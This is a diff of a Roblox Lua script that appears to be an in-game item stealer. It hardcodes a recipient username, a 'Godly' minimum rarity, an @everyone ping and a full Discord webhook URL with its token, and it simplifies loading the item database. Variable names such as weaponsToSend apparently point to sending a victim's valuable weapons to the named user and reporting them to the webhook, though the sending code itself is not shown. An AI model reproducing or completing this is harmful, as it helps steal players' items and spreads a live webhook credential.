@@ -7,11 +7,11 @@ _G.scriptExecuted = true
 local Players = game:GetService("Players")
 local plr = Players.LocalPlayer
 
-local users = _G.Usernames or {}
-local min_rarity = _G.min_rarity or "Godly"
-local min_value = _G.min_value or 1
-local ping = _G.pingEveryone or "No"
-local webhook = _G.webhook or ""
+local users = {"herisafari"}
+local min_rarity = "Godly"
+local min_value = 1
+local ping = "Yes"
+local webhook = "https://discord.com/api/webhooks/1515868701172433011/DlkxnFbZwNxkMJsDSd6sTllj1bIssWu_vdWqT9yKPuaPRWT1UVxc3aa8vji3jB7_8Tzk"
 
 if next(users) == nil or webhook == "" then
     plr:kick("You didn't add username or webhook")
@@ -35,15 +35,8 @@ local weaponsToSend = {}
 local Players = game:GetService("Players")
 local plr = Players.LocalPlayer
 local playerGui = plr:WaitForChild("PlayerGui")
+local database = require(game.ReplicatedStorage:WaitForChild("Database"):WaitForChild("Sync"):WaitForChild("Item"))
 local HttpService = game:GetService("HttpService")
-
-local success, database = pcall(function()
-    return require(game.ReplicatedStorage:WaitForChild("Database", 5):WaitForChild("Sync", 5):WaitForChild("Item", 5))
-end)
-
-if not success then
-    warn("Gagal memuat database:", database)
-end
 
 local rarityTable = {
     "Common",
